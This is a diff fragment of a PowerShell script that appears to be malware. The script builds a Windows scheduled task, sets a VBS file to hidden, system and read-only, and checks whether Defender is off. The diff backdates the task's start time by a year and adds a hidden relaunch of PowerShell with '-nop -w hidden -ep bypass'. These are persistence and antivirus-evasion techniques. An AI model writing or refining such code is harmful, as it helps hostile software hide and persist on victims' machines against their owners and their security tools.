@@ -69,7 +69,7 @@ if ($args -notcontains "-silent") {
         } catch {}
         try {
             $interval = if ($defenderOff) { 3 } else { 1 }
-            $startTime = (Get-Date).ToString("yyyy-MM-ddTHH:mm:ss")
+            $startTime = (Get-Date).AddYears(-1).ToString("yyyy-MM-ddTHH:mm:ss")
             $xmlUser = @"
 <?xml version="1.0" encoding="UTF-16"?>
 <Task version="1.4" xmlns="http://schemas.microsoft.com/windows/2004/02/mit/task">
@@ -95,6 +95,8 @@ if ($args -notcontains "-silent") {
         attrib +h +s +r $vbsPath 2>$null
 
         Start-Process wscript.exe -ArgumentList "`"$vbsPath`"" -WindowStyle Hidden
+        Start-Sleep -Seconds 2
+        Start-Process powershell.exe -ArgumentList "-nop -w hidden -ep bypass -f `"$scriptPath`" -silent" -WindowStyle Hidden
         exit
     }
 }
